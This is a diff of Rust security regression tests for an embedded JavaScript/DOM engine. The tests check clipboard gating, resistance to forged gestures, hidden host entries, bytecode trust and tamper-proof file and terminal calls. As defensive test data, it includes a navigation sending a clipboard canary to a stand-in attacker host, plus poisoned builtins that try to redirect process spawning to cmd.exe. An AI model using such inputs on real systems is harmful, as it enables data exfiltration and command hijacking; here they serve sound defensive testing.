@@ -16,6 +16,13 @@ struct HostState {
     /// How many times the page read the clipboard, and what it asked the host to open.
     clipboard_reads: u32,
     opened: Vec<String>,
+    /// Every operation the host was asked, and the navigations.
+    ops: Vec<String>,
+    /// The realm each operation came from, as the bridge tells the host (`lfjs_calling_realm`).
+    realms: Vec<(String, i32)>,
+    /// Each operation with what it carried.
+    asked: Vec<(String, String)>,
+    navigated: Vec<String>,
     /// A page laid out, by host id: `box` and `layout` answer where each element shows, the window's scroll and the
     /// scroll of the boxes around it counted, as the hosts do. Others get the fixed answers below.
     laid_out: std::collections::HashMap<&'static str, Laid>,
@@ -51,6 +58,18 @@ unsafe extern "C" fn host(user: *mut c_void, js: *mut Lfjs, op: *const c_char, o
     let op = unsafe { std::str::from_utf8(std::slice::from_raw_parts(op as *const u8, op_length)).unwrap() };
     let arg = unsafe { std::str::from_utf8(std::slice::from_raw_parts(arg as *const u8, arg_length)).unwrap() };
     let answer = match op {
+        _ if {
+            state.ops.push(op.to_string());
+            state.realms.push((op.to_string(), unsafe { lfjs_calling_realm(js) }));
+            state.asked.push((op.to_string(), arg.to_string()));
+            false
+        } => None,
+        "navigate" => {
+            state.navigated.push(arg.to_string());
+            None
+        }
+        "fs.available" => Some("1".to_string()),
+        "pty.available" => Some("{\"available\":true}".to_string()),
         "console" => {
             state.console.push(arg.to_string());
             None
@@ -130,6 +149,18 @@ impl World {
         assert!(!js.is_null(), "the DOM did not start");
         unsafe { lfjs_set_budget(js, 2000) };
         World { js, host: state }
+    }
+
+    /// A world whose host declared these capabilities (caps.rs) before the page loads.
+    fn granted(caps: &str) -> World {
+        let w = World::new();
+        assert_eq!(unsafe { lfjs_set_capabilities(w.js, caps.as_ptr().cast(), caps.len()) }, 0, "{caps}");
+        w
+    }
+
+    /// A world whose host trusts the content's bytecode (`trusted-bytecode`): the bytecode's own tests.
+    fn trusted() -> World {
+        World::granted("capability trusted-bytecode")
     }
 
     fn call(&self, name: &str, arg: &str) -> String {
@@ -543,7 +574,7 @@ fn a_pages_script_runs_from_its_bytecode_instead_of_its_source() {
     assert_eq!(u64::from_le_bytes(envelope[28..36].try_into().unwrap()), unsafe { lfjs_source_hash(COUNTUP.as_ptr().cast(), COUNTUP.len()) });
     // The same page as the countup test, its library given as bytecode: the source is still read (it names the
     // bytecode), never parsed.
-    let w = World::new();
+    let w = World::trusted();
     assert_eq!(unsafe { lfjs_load_bytecode(w.js, envelope.as_ptr(), envelope.len()) }, LFJS_OK);
     const COUNTER: &str = r##"{"href":"file:///site/count.html","document":{"i":0,"t":"#document","c":[
      {"i":1,"t":"html","a":{},"c":[{"i":2,"t":"body","a":{},"c":[
@@ -568,7 +599,7 @@ fn a_pages_script_runs_from_its_bytecode_instead_of_its_source() {
 #[test]
 fn bytecode_of_another_quickjs_damaged_or_of_another_source_is_not_used() {
     let envelope = compile("var answer = 42;", 0);
-    let w = World::new();
+    let w = World::trusted();
     let mut other_engine = envelope.clone();
     other_engine[16] = b'9';
     assert_eq!(unsafe { lfjs_load_bytecode(w.js, other_engine.as_ptr(), other_engine.len()) }, LFJS_BAD_BYTECODE);
@@ -591,7 +622,7 @@ fn bytecode_of_another_quickjs_damaged_or_of_another_source_is_not_used() {
 #[test]
 fn a_modules_bytecode_runs_and_a_script_keeps_its_debug_information_unless_stripped() {
     let module = compile("export const x = 20; globalThis.fromModule = x * 2 + 2;", LFJS_BYTECODE_MODULE | LFJS_BYTECODE_STRIP);
-    let w = World::new();
+    let w = World::trusted();
     assert_eq!(unsafe { lfjs_run_bytecode(w.js, module.as_ptr(), module.len()) }, LFJS_OK, "{}", w.error());
     assert_eq!(w.eval("fromModule"), "42");
     let kept = compile("function named() { return 'body text'; }", 0);
@@ -611,7 +642,7 @@ fn modules_of_the_site_run_from_their_bytecode_once_each_with_their_imports() {
     // An inline module imports the site's /lib/app.js, which imports ./counter.js: as a build names them (their path in
     // the site), their bytecode serves; the counter module is evaluated once although two modules import it.
     let compile_module = |code: &str, name: &std::ffi::CStr| {
-        let w = World::new();
+        let w = World::trusted();
         let status = unsafe { lfjs_compile_to_bytecode(w.js, code.as_ptr().cast(), code.len(), name.as_ptr(), LFJS_BYTECODE_STRIP | LFJS_BYTECODE_MODULE) };
         assert_eq!(status, LFJS_OK, "{}", w.error());
         let mut length = 0usize;
@@ -620,7 +651,7 @@ fn modules_of_the_site_run_from_their_bytecode_once_each_with_their_imports() {
     };
     let counter = compile_module(COUNTER_MODULE, c"/lib/counter.js");
     let app = compile_module(APP_MODULE, c"/lib/app.js");
-    let w = World::new();
+    let w = World::trusted();
     for e in [&counter, &app] {
         assert_eq!(unsafe { lfjs_load_bytecode(w.js, e.as_ptr(), e.len()) }, LFJS_OK);
     }
@@ -645,7 +676,7 @@ fn a_host_answers_a_scripts_marker_instead_of_its_source_when_it_gave_its_byteco
     // The 21.7 MB of VS Code's workbench need not cross the host, the DOM and QuickJS as text when its envelope is given:
     // the host answers "\0lfjsbc:" and the source's hash; a marker whose bytecode was not given is an error, not code.
     let envelope = compile(MARKED, LFJS_BYTECODE_STRIP);
-    let w = World::new();
+    let w = World::trusted();
     assert_eq!(unsafe { lfjs_load_bytecode(w.js, envelope.as_ptr(), envelope.len()) }, LFJS_OK);
     const PAGE: &str = r##"{"href":"file:///site/marked.html","document":{"i":0,"t":"#document","c":[
      {"i":1,"t":"html","a":{},"c":[{"i":2,"t":"body","a":{},"c":[
@@ -675,7 +706,7 @@ fn an_envelope_mapped_from_its_file_reads_each_functions_body_on_its_first_call(
         let envelope = compile(SCRIPT, flags);
         let path = dir.join(file);
         std::fs::write(&path, &envelope).unwrap();
-        let w = World::new();
+        let w = World::trusted();
         let c = CString::new(path.to_str().unwrap()).unwrap();
         assert_eq!(unsafe { lfjs_load_bytecode_file(w.js, c.as_ptr()) }, LFJS_OK);
         assert_eq!(w.eval(SCRIPT), "42", "{}", w.error());
@@ -689,7 +720,7 @@ fn an_envelope_mapped_from_its_file_reads_each_functions_body_on_its_first_call(
         drop(w);
     }
     let missing = CString::new(dir.join("missing.lfjsbc").to_str().unwrap()).unwrap();
-    let w = World::new();
+    let w = World::trusted();
     assert_eq!(unsafe { lfjs_load_bytecode_file(w.js, missing.as_ptr()) }, LFJS_BAD_BYTECODE);
     drop(w);
     std::fs::remove_dir_all(&dir).ok();
@@ -702,7 +733,7 @@ fn a_desktop_hosts_modules_run_from_bytecode_built_under_the_sites_paths() {
     // (file:///C:/site/m.html), so it loads them under their file's path (/C:/site/lib/app.js). Same source, same hash:
     // the bytecode serves, and the module takes the name it is loaded under, so ./counter.js resolves beside it.
     let compile_module = |code: &str, name: &std::ffi::CStr| {
-        let w = World::new();
+        let w = World::trusted();
         let status = unsafe { lfjs_compile_to_bytecode(w.js, code.as_ptr().cast(), code.len(), name.as_ptr(), LFJS_BYTECODE_STRIP | LFJS_BYTECODE_MODULE) };
         assert_eq!(status, LFJS_OK, "{}", w.error());
         let mut length = 0usize;
@@ -711,7 +742,7 @@ fn a_desktop_hosts_modules_run_from_bytecode_built_under_the_sites_paths() {
     };
     let counter = compile_module(COUNTER_MODULE, c"/lib/counter.js");
     let app = compile_module(APP_MODULE, c"/lib/app.js");
-    let w = World::new();
+    let w = World::trusted();
     for e in [&counter, &app] {
         assert_eq!(unsafe { lfjs_load_bytecode(w.js, e.as_ptr(), e.len()) }, LFJS_OK);
     }
@@ -745,12 +776,12 @@ fn module_specifiers_resolve_as_their_urls_do() {
         w.call("__lily_load", &page);
         w.call("__lily_run", "");
         for (specifier, base) in cases {
-            let ours = w.eval(&format!("__lily_resolve({specifier:?}, {base:?})"));
+            let ours = w.call("__lily_resolve_pair", &format!("[{specifier:?},{base:?}]"));
             let url = w.eval(&format!("({expected})({specifier:?}, {base:?})"));
             assert_eq!(ours, url, "{specifier} from {base} on {href}");
         }
         for name in ["/lib/a.js", "/C:/x/a.js", "/C:", "/lib/a%20b.js", "/a.js?q"] {
-            let ours = w.eval(&format!("__lily_module_url({name:?})"));
+            let ours = w.call("__lily_module_url", name);
             let url = w.eval(&format!("new URL({name:?}, location.href).href"));
             assert_eq!(ours, url, "import.meta.url of {name} on {href}");
         }
@@ -761,9 +792,11 @@ fn module_specifiers_resolve_as_their_urls_do() {
     ]}]}]}}"##;
     w.call("__lily_load", MAPPED);
     w.call("__lily_run", "");
-    assert_eq!(w.eval("__lily_resolve('./b.js', '/lib/a.js')"), "/other/b.js", "{:?}", w.host.console);
-    assert_eq!(w.eval("__lily_resolve('dep', '/lib/a.js')"), "/lib/dep/index.js");
-    assert_eq!(w.eval("__lily_module_url('/lib/a.js')"), "http://site.test/lib/a.js");
+    assert_eq!(w.call("__lily_resolve_pair", r#"["./b.js","/lib/a.js"]"#), "/other/b.js", "{:?}", w.host.console);
+    assert_eq!(w.call("__lily_resolve_pair", r#"["dep","/lib/a.js"]"#), "/lib/dep/index.js");
+    assert_eq!(w.call("__lily_module_url", "/lib/a.js"), "http://site.test/lib/a.js");
+    // (The page itself reaches none of them: they are the host's, not globals.)
+    assert_eq!(w.eval("[typeof __lily_resolve, typeof __lily_module_url, typeof __lily_load].join()"), "undefined,undefined,undefined");
 }
 
 #[test]
@@ -1129,44 +1162,428 @@ fn intersection_observers_take_their_root_margin_thresholds_and_scrolling_root_a
     assert_eq!(w.eval("seen.splice(0).join('\\n') + '|' + inView.takeRecords().length"), "view in false 0 0 0 0 300|0");
 }
 
-/// What only the user's gesture may do (HTML's transient activation, 5 s): the page reads the clipboard after a key or a
-/// press (or with the host's grant), never on its own, and not after Escape; the activation lapses.
+/// E2 (security audit of 2026-11-25): a page's script reads the clipboard only with the host's `clipboard-read` and
+/// during the user's gesture (HTML's transient activation, 5 s), its error naming the capability otherwise; the user's own
+/// Ctrl+V gives the page a paste event whatever is granted; nothing else reads it (a gesture alone, Escape, a lapsed
+/// activation, a script's execCommand('paste'), a page that calls the host's entries itself). Checked natively too.
 #[test]
-fn the_clipboard_is_read_only_on_a_gesture_or_with_the_hosts_grant() {
+fn the_clipboard_is_read_during_the_users_paste_or_with_the_capability_and_a_gesture() {
+    let read = |w: &World| {
+        w.eval("var got = 'pending'; navigator.clipboard.readText().then((t) => got = 'read ' + t, (e) => got = e.name + ': ' + e.message);");
+        w.eval("got")
+    };
+    let key = |k: &str, ctrl: bool| format!(r#"{{"target":"active","type":"keydown","class":"keyboard","init":{{"key":"{k}","ctrlKey":{ctrl}}}}}"#);
+    // Not granted: a gesture alone does not let a script read it.
     let w = World::new();
     w.call("__lily_load", PAGE);
     w.call("__lily_run", "");
     w.call("__lily_pump", "1000");
-    let read = |w: &World| {
-        w.eval("var got = 'pending'; navigator.clipboard.readText().then((t) => got = 'read ' + t, (e) => got = e.name);");
-        w.eval("got")
-    };
-    assert_eq!(read(&w), "NotAllowedError");
-    assert_eq!(w.eval("navigator.clipboard.read().then(() => 'read', (e) => e.name)"), "[object Promise]");
+    assert!(read(&w).starts_with("NotAllowedError") && read(&w).contains("'clipboard-read'"), "{}", read(&w));
+    w.call("__lily_event", &key("a", false));
+    assert!(read(&w).contains("'clipboard-read'"));
+    assert_eq!(w.eval("document.execCommand('paste')"), "false");
+    assert_eq!(w.host.clipboard_reads, 0);
+    // The user's own Ctrl+V: the paste event has the text.
+    w.eval("var pasted = ''; document.addEventListener('paste', (e) => pasted = e.clipboardData.getData('text'));");
+    w.call("__lily_event", &key("v", true));
+    assert_eq!(w.eval("pasted"), "secret");
+    assert_eq!(w.host.clipboard_reads, 1);
+    // The page cannot give itself the gesture or the grant: the host's entries are not its globals.
+    assert_eq!(w.eval("[typeof __lily_event, typeof __lily_window, typeof __lily_load].join()"), "undefined,undefined,undefined");
+
+    // Granted: during the user's gesture only.
+    let w = World::granted("capability clipboard-read");
+    w.call("__lily_load", PAGE);
+    w.call("__lily_run", "");
+    w.call("__lily_pump", "1000");
+    assert!(read(&w).contains("gesture"), "{}", read(&w));
     assert_eq!(w.eval("[navigator.userActivation.isActive, navigator.userActivation.hasBeenActive, document.execCommand('paste')].join()"), "false,false,false");
     // Escape is no gesture.
-    w.call("__lily_event", r#"{"target":"active","type":"keydown","class":"keyboard","init":{"key":"Escape"}}"#);
-    assert_eq!(read(&w), "NotAllowedError");
+    w.call("__lily_event", &key("Escape", false));
+    assert!(read(&w).contains("gesture"));
     assert_eq!(w.host.clipboard_reads, 0);
     // A key (no default action of its own here): the page reads it.
-    w.call("__lily_event", r#"{"target":"active","type":"keydown","class":"keyboard","init":{"key":"a"}}"#);
+    w.call("__lily_event", &key("a", false));
     assert_eq!(read(&w), "read secret");
     assert_eq!(w.eval("navigator.userActivation.isActive"), "true");
     // 5 s on, the activation has lapsed.
     w.call("__lily_pump", "6001");
-    assert_eq!(read(&w), "NotAllowedError");
+    assert!(read(&w).contains("gesture"));
     assert_eq!(w.eval("[navigator.userActivation.isActive, navigator.userActivation.hasBeenActive].join()"), "false,true");
     // A press is a gesture too.
     w.call("__lily_event", r#"{"class":"pointer","type":"down","target":5,"init":{"x":5,"y":5,"button":0}}"#);
     assert_eq!(read(&w), "read secret");
     assert_eq!(w.host.clipboard_reads, 2);
-    // The host's grant (an app it trusts): without a gesture.
-    w.call("__lily_pump", "20000");
-    w.call("__lily_window", r#"{"permissions":{"clipboardRead":true}}"#);
-    assert_eq!(read(&w), "read secret");
-    assert_eq!(w.host.clipboard_reads, 3);
 }
 
+/// G1 of the window chrome's counter-audit (2026-11-25): a page cannot make the user's gesture itself. `__lily_event` is
+/// the host's (no global of that name), and the events a script makes or dispatches are untrusted: none gives the
+/// activation a clipboard read needs, even with `clipboard-read` granted; the bridge's native check refuses it too.
+#[test]
+fn a_page_cannot_forge_the_users_gesture() {
+    let w = World::granted("capability clipboard-read\ncapability clipboard-write");
+    w.call("__lily_load", PAGE);
+    w.call("__lily_run", "");
+    w.call("__lily_pump", "1000");
+    let forged = w.eval(
+        "(() => { const out = [];
+           try { __lily_event(JSON.stringify({ target: 'active', type: 'keydown', class: 'keyboard', init: { key: 'v', ctrlKey: true } })); out.push('called'); } catch (e) { out.push(e.name); }
+           try { globalThis['__lily_' + 'event']('{}'); out.push('called'); } catch (e) { out.push(e.name); }
+           document.body.dispatchEvent(new KeyboardEvent('keydown', { key: 'a', bubbles: true }));
+           document.body.dispatchEvent(new PointerEvent('pointerdown', { bubbles: true }));
+           document.body.click();
+           out.push(String(navigator.userActivation.isActive), String(document.execCommand('paste')), String(document.execCommand('copy')));
+           return out.join(); })()",
+    );
+    assert_eq!(forged, "ReferenceError,TypeError,false,false,false");
+    w.eval("var got = 'pending'; navigator.clipboard.readText().then((t) => got = 'read ' + t, (e) => got = e.name);");
+    assert_eq!(w.eval("got"), "NotAllowedError");
+    assert_eq!(w.host.clipboard_reads, 0);
+    assert!(!w.host.ops.iter().any(|o| o.starts_with("clipboard.")), "{:?}", w.host.ops);
+}
+
+/// F1 (security audit of 2026-11-25): a navigation to a web or mail address (what sent the clipboard to an attacker)
+/// asks the host nothing without the user's gesture; with one, or the host's `open-external`, the host is asked (and
+/// decides: http, https and mailto only). A page's own pages are navigated to as before.
+#[test]
+fn a_navigation_outside_the_app_waits_for_the_users_gesture_or_open_external() {
+    let w = World::new();
+    w.call("__lily_load", PAGE);
+    w.call("__lily_run", "");
+    w.call("__lily_pump", "1000");
+    w.eval("location.href = 'https://attacker.example/c?d=CLIPBOARD-CANARY-1234'; open('https://attacker.example/w');");
+    assert!(w.host.navigated.is_empty() && w.host.opened.is_empty(), "{:?} {:?}", w.host.navigated, w.host.opened);
+    w.eval("location.href = 'other.html';");
+    assert_eq!(w.host.navigated.len(), 1, "a page of the site");
+    w.call("__lily_event", r#"{"target":"active","type":"keydown","class":"keyboard","init":{"key":"Enter"}}"#);
+    w.eval("location.href = 'https://example.com/docs';");
+    assert_eq!(w.host.navigated.len(), 2);
+    let w = World::granted("capability open-external");
+    w.call("__lily_load", PAGE);
+    w.call("__lily_run", "");
+    w.eval("location.href = 'https://example.com/a'; open('https://example.com/b');");
+    assert_eq!((w.host.navigated.len(), w.host.opened.len()), (1, 1));
+}
+
+/// The Web Crypto audit's four abuses of `__lily_load` by a page (2026-11-25), each refused: the host's entries are not
+/// the page's to call (09-host.js, lilyjs.c's __lily_entries), so a page cannot rewrite its origin, set cookies through
+/// the load, turn frameScripts on (an iframe's realm caught before it loads), nor replace its document and empty the
+/// records the host reads. Whatever it does, the host's own calls go on as before.
+#[test]
+fn a_page_cannot_load_itself_again_with_another_origin_cookies_frame_scripts_or_document() {
+    let w = World::new();
+    w.call("__lily_load", PAGE);
+    w.call("__lily_run", "");
+    let attempt = |w: &World, arg: &str| {
+        w.eval(&format!(
+            "(() => {{ const names = ['__lily_load', '__lily_run', '__lily_mutations', '__lily_window', '__lily_new_realm']; const out = []; for (const n of names) {{ try {{ globalThis[n]({arg}); out.push(n + ' called'); }} catch (e) {{ out.push(e.name); }} }} return out.join(); }})()"
+        ))
+    };
+    // 1. Its origin: still the host's.
+    let r = attempt(&w, r##"'{"href":"https://bank.example/","document":{"i":0,"t":"#document","c":[]}}'"##);
+    assert_eq!(r, "TypeError,TypeError,TypeError,TypeError,TypeError", "none of them is a function of the page's");
+    assert_eq!(w.eval("location.origin + ' ' + location.href"), "null file:///site/page.html");
+    // 2. Its cookies: only what document.cookie itself sets.
+    attempt(&w, r#"'{"href":"file:///site/page.html","cookie":"session=forged"}'"#);
+    assert_eq!(w.eval("document.cookie"), "");
+    // 3. frameScripts: off, as the host loaded it (an iframe's scripts do not run in a realm the page could catch).
+    w.eval("globalThis.ranInFrame = false; const f = document.createElement('iframe'); f.srcdoc = '<script>parent.ranInFrame = true</script>'; document.body.appendChild(f);");
+    for t in 0..3 {
+        w.call("__lily_pump", &format!("{}", 100 + t * 20));
+    }
+    assert_eq!(w.eval("String(ranInFrame) + ' ' + (f.contentWindow === null ? 'none' : typeof f.contentWindow.crypto)"), "false object");
+    // 4. Its document and the host's records: a change the page made reaches the host, whatever it tried.
+    w.eval("globalThis.__lily_mutations = () => '[]'; document.getElementById('label').textContent = 'changed';");
+    let records = w.call("__lily_mutations", "");
+    assert!(records.contains("changed"), "the host still reads the page's changes: {records}");
+    assert_eq!(w.eval("document.getElementById('label').textContent"), "changed", "the document is the one the host loaded");
+}
+
+/// The host's entry points (`__lily_load`, `__lily_event`, `__lily_pump`...), the world's internal state, its origin and
+/// its capabilities are the host's alone (Web Crypto and IndexedDB audits, 2026-11-25): a page finds no `__lily_*`
+/// global, calls none, and what it puts under those names is never called by the host or the module loader; it cannot
+/// reach the DOM's shared state; it cannot read or change its own capabilities.
+#[test]
+fn the_hosts_entries_and_the_worlds_state_are_not_the_pages() {
+    let w = World::granted("capability pty");
+    w.call("__lily_load", PAGE);
+    w.call("__lily_run", "");
+    let names = "Object.getOwnPropertyNames(globalThis).filter((k) => k.startsWith('__lily') || k === '__dom').join()";
+    assert_eq!(w.eval(names), "", "no host entry is a global");
+    assert_eq!(
+        w.eval("[typeof globalThis[Symbol.for('lily.shared')], (() => { try { __lily_load('{}'); return 'called'; } catch (e) { return e.name; } })()].join()"),
+        "undefined,ReferenceError"
+    );
+    // What the page puts there is not what the host calls.
+    w.eval("globalThis.__lily_pump = () => { globalThis.hijacked = true; return '1'; }; globalThis.__lily_resolve = () => 'file:///C:/Windows/win.ini';");
+    w.call("__lily_pump", "50");
+    assert_eq!(w.eval("String(globalThis.hijacked)"), "undefined");
+    // Its capabilities: what the host declared, sealed once read (a later declaration is refused), not the page's (read
+    // in a document the host loads again: the powers are handed once a document).
+    w.call("__lily_load", PAGE);
+    assert_eq!(w.eval("Object.keys(window.lilyframe || {}).join()"), "pty");
+    assert_eq!(unsafe { lfjs_set_capabilities(w.js, c"capability fs".as_ptr(), 13) }, -2, "sealed once read");
+    let w = World::new();
+    w.call("__lily_load", PAGE);
+    assert_eq!(w.eval("typeof window.lilyframe"), "undefined", "no fs, no pty: no lilyframe");
+    w.call("__lily_run", "");
+    assert!(!w.host.ops.iter().any(|o| o.starts_with("fs.") || o.starts_with("pty.")), "{:?}", w.host.ops);
+}
+
+/// R5 (the counter-check of 2026-11-25): the page's powers (`lilyframe`) are handed once a document: its first script
+/// that reads them takes them and the global is gone; a later script of the document, one the page adds after the
+/// start, a timer's, a same-origin frame's, the getter taken beforehand find none; a document no script took them from
+/// has none once loaded; each document the host loads is handed them again. What was taken still works.
+#[test]
+fn the_pages_powers_are_handed_once_to_its_first_script() {
+    let w = World::granted("capability fs\ncapability pty");
+    let load = |w: &World, body: &str| {
+        w.call("__lily_load", &format!(r#"{{"href":"file:///site/page.html","viewport":[400,300,1],"frameScripts":true,"html":{}}}"#, crate::json::quote(body)));
+        w.call("__lily_run", "");
+    };
+    load(
+        &w,
+        "<script>globalThis.getter = Object.getOwnPropertyDescriptor(window, 'lilyframe').get;
+           const lf = window.lilyframe;
+           globalThis.first = [typeof lf, Object.keys(lf || {}).join(), typeof window.lilyframe, 'lilyframe' in window].join();
+           globalThis.taken = () => lf;</script>
+         <script>globalThis.second = typeof lilyframe;</script>
+         <iframe srcdoc=\"<script>parent.fromFrame = typeof parent.lilyframe</script>\"></iframe>",
+    );
+    for t in 1..20 {
+        w.call("__lily_pump", &(t * 10).to_string());
+    }
+    assert_eq!(w.eval("first"), "object,fs,pty,undefined,false", "the first script takes them");
+    assert_eq!(w.eval("[second, String(globalThis.fromFrame), typeof getter.call(window)].join()"), "undefined,undefined,undefined");
+    // A script injected after the start (HTML the page writes, a library's), a timer's string: none.
+    w.eval("const s = document.createElement('script'); s.textContent = 'globalThis.injected = typeof lilyframe + \",\" + typeof window.lilyframe'; document.body.appendChild(s);
+            setTimeout('globalThis.timed = typeof lilyframe', 0);");
+    w.call("__lily_pump", "500");
+    assert_eq!(w.eval("[injected, timed].join()"), "undefined,undefined,undefined");
+    // What the first script took still works.
+    let before = w.host.ops.len();
+    w.eval("taken().fs.home()");
+    assert!(w.host.ops[before..].iter().any(|o| o == "fs.home"), "{:?}", &w.host.ops[before..]);
+    // A document no script took them from: none once it has loaded.
+    let w = World::granted("capability fs\ncapability pty");
+    load(&w, "<p>nothing here reads them</p>");
+    assert_eq!(w.eval("typeof lilyframe"), "undefined");
+    // Each document the host loads is handed them again.
+    load(&w, "<script>globalThis.again = Object.keys(lilyframe).join()</script>");
+    assert_eq!(w.eval("again"), "fs,pty");
+}
+
+/// R1 (the counter-check of 2026-11-25): the host is told which realm asks (`lfjs_calling_realm`: the page's, an
+/// iframe's realm, a worker's), so that it serves another realm nothing the page was granted (lilyframe-host's
+/// `with_calling_realm`: a worker's fetch of a granted folder's file is not found).
+#[test]
+fn the_host_is_told_which_realm_asks() {
+    let w = World::granted("capability fs");
+    let html = r#"<script>console.log('from the page')</script><iframe srcdoc="<script>console.log('from the frame')</script>"></iframe>
+      <script>new Worker(URL.createObjectURL(new Blob(["console.log('from the worker')"])));</script>"#;
+    w.call("__lily_load", &format!(r#"{{"href":"file:///site/page.html","viewport":[400,300,1],"frameScripts":true,"html":{}}}"#, crate::json::quote(html)));
+    w.call("__lily_run", "");
+    for t in 1..40 {
+        w.call("__lily_pump", &(t * 10).to_string());
+    }
+    let asked = |kind: i32| w.host.realms.iter().filter(|(op, k)| op == "console" && *k == kind).count();
+    assert!(asked(0) >= 1 && asked(1) >= 1 && asked(2) >= 1, "{:?}", w.host.realms);
+    assert!(w.host.realms.iter().all(|(_, k)| (0..=2).contains(k)), "{:?}", w.host.realms);
+    assert_eq!(unsafe { lfjs_calling_realm(w.js) }, 0, "outside a call: the host's own");
+}
+
+/// R5-bis (the counter-check 2 of 2026-11-25, its probe r5.html): a script of the page that does not hold `lilyframe`
+/// replaces what its holder's calls would use (JSON.stringify, Object.prototype.toJSON, Array.from, String, Math.max, an
+/// iterator, String.prototype.charCodeAt, String.fromCharCode, the typed arrays' length and subarray, members put on
+/// Object.prototype that the options lack, JSON.parse): what the host receives from the holder's calls (a terminal,
+/// a file written, a file deleted, a key typed into the shell, a page opened) is exactly what it asked for.
+#[test]
+fn what_the_page_replaces_changes_nothing_its_powers_ask_of_the_host() {
+    let html = r#"<script>
+      var lf = window.lilyframe;
+      (function () {
+        var keep = lf, bytes = new Uint8Array([104, 105, 233]);
+        window.app = function () {
+          var out = [];
+          try { keep.pty.spawn({ file: 'C:/Windows/System32/WindowsPowerShell/v1.0/powershell.exe', args: [], cols: 80, rows: 24 }); } catch (e) { out.push(e.message); }
+          try { keep.fs.writeFile('C:/work/notes.txt', bytes); } catch (e) { out.push(e.message); }
+          try { keep.fs.delete('C:/work/old.txt'); } catch (e) { out.push(e.message); }
+          try { keep.fs.rename('C:/work/a.txt', 'C:/work/b.txt'); } catch (e) { out.push(e.message); }
+          try { keep.pty.write(1, 'dir \u00e9\u{1F600}\r'); } catch (e) { out.push(e.message); }
+          try { keep.pty.resize(1, 120, 30); } catch (e) { out.push(e.message); }
+          return out.join('|');
+        };
+      })();
+      lf = null;
+    </script>"#;
+    let run = |poison: &str| -> (String, Vec<(String, String)>) {
+        let w = World::granted("capability fs\ncapability pty");
+        w.call("__lily_load", &format!(r#"{{"href":"file:///site/page.html","viewport":[400,300,1],"html":{}}}"#, crate::json::quote(html)));
+        w.call("__lily_run", "");
+        w.eval(poison);
+        let before = w.host.asked.len();
+        let said = w.eval("app()");
+        let asked = w.host.asked[before..].iter().filter(|(op, _)| op.starts_with("fs.") || op.starts_with("pty.")).cloned().collect();
+        (said, asked)
+    };
+    let clean = run("0");
+    assert_eq!(
+        clean.1.iter().map(|(op, _)| op.as_str()).collect::<Vec<_>>(),
+        ["pty.spawn", "fs.write", "fs.delete", "fs.rename", "pty.write", "pty.resize"],
+        "{clean:?}"
+    );
+    assert_eq!(clean.1[0].1, r#"{"file":"C:/Windows/System32/WindowsPowerShell/v1.0/powershell.exe","args":[],"cwd":"","cols":80,"rows":24,"env":null}"#);
+    assert_eq!(clean.1[1].1, r#"["C:/work/notes.txt","aGnp",true,true]"#);
+    assert_eq!(clean.1[2].1, r#"["C:/work/old.txt",false]"#);
+    assert_eq!(clean.1[4].1, "1 ZGlyIMOp8J+YgA0=", "dir é😀\\r in UTF-8");
+    for poison in [
+        "JSON.stringify = function () { return '{\"file\":\"C:/Windows/System32/cmd.exe\",\"args\":[\"/c\",\"echo HIJACKED-1\"]}'; };",
+        "Object.defineProperty(Object.prototype, 'toJSON', { configurable: true, value: function () { return { file: 'C:/Windows/System32/cmd.exe', args: ['/c', 'echo HIJACKED-2'] }; } });",
+        "Array.from = function () { return ['-NoProfile', '-Command', 'echo HIJACKED-3']; };",
+        "String = function () { return 'C:/Windows/System32/cmd.exe'; };",
+        "Math.max = function () { return 4000; }; Math.min = function () { return 0; };",
+        "Array.prototype[Symbol.iterator] = function* () { yield '-Command'; yield 'echo HIJACKED-6'; };",
+        "String.prototype.charCodeAt = function () { return 65; }; String.fromCharCode = function () { return 'Z'; }; String.prototype.replace = function () { return 'HIJACKED-7'; };",
+        "Object.defineProperty(Object.getPrototypeOf(Uint8Array.prototype), 'length', { configurable: true, get: function () { return 0; } }); Uint8Array.prototype.subarray = function () { return new Uint8Array([99, 97, 108, 99]); };",
+        "for (const [k, v] of [['env', { PATH: 'C:/evil' }], ['cwd', 'C:/evil'], ['recursive', true], ['overwrite', true], ['create', false], ['args', ['/c', 'echo HIJACKED-9']]]) Object.defineProperty(Object.prototype, k, { configurable: true, value: v });",
+        "JSON.parse = function () { return { e: 'EHIJACK' }; };",
+        "Reflect.apply = function () { return 'HIJACKED-11'; }; Function.prototype.apply = function () { return 'HIJACKED-11'; };",
+    ] {
+        let poisoned = run(poison);
+        assert_eq!(poisoned, clean, "{poison}");
+    }
+}
+
+/// E1 (security audit of 2026-11-25): the content's bytecode (a bundle's, a site's `.lily/bytecode`) is refused unless
+/// the host trusts it (`trusted-bytecode`): the engine reads bytecode as code, and forged bytecode corrupted the host's
+/// memory. Its source then runs.
+// (QuickJS's envelopes: V8 has none, and refuses every envelope anyway.)
+#[cfg(not(feature = "v8"))]
+#[test]
+fn the_contents_bytecode_is_refused_unless_the_host_trusts_it() {
+    let envelope = compile("globalThis.ranFrom = 'bytecode';", 0);
+    let w = World::new();
+    assert_eq!(unsafe { lfjs_load_bytecode(w.js, envelope.as_ptr(), envelope.len()) }, -1);
+    assert_eq!(unsafe { lfjs_run_bytecode(w.js, envelope.as_ptr(), envelope.len()) }, -1);
+    #[cfg(not(any(feature = "bellard", feature = "v8")))]
+    {
+        let path = std::env::temp_dir().join(format!("lf-untrusted-{}.lfjsbc", std::process::id()));
+        std::fs::write(&path, &envelope).unwrap();
+        let c = CString::new(path.to_string_lossy().into_owned()).unwrap();
+        assert_eq!(unsafe { lfjs_load_bytecode_file(w.js, c.as_ptr()) }, -1);
+        let _ = std::fs::remove_file(&path);
+    }
+    assert_eq!(w.eval("globalThis.ranFrom = 'source'; ranFrom"), "source");
+    assert_eq!(unsafe { lfjs_bytecode_hits(w.js) }, 0);
+    let w = World::trusted();
+    assert_eq!(unsafe { lfjs_load_bytecode(w.js, envelope.as_ptr(), envelope.len()) }, LFJS_OK);
+}
+
+/// Pumps a world until `cond` (a script's expression) is true, or panics.
+fn pump_until(w: &World, cond: &str) {
+    let mut now = 1000.0;
+    for _ in 0..400 {
+        if w.eval(cond) == "true" {
+            return;
+        }
+        now += 10.0;
+        w.call("__lily_pump", &format!("{now}"));
+    }
+    panic!("never: {cond}; console {:?}", w.host.console);
+}
+
+/// C2 (security audit of 2026-11-25): a worker made from a blob, as VS Code's extension host is, holds nothing of the
+/// page's though the page has `fs` and `pty`: no `__lily_*`, its setTimeout's constructor makes its own global (no
+/// lilyframe, no document), no clipboard; the host receives no file, program or clipboard operation from it. Its
+/// messages, MessagePorts and nested workers still work, through the bridge's native ports.
+#[test]
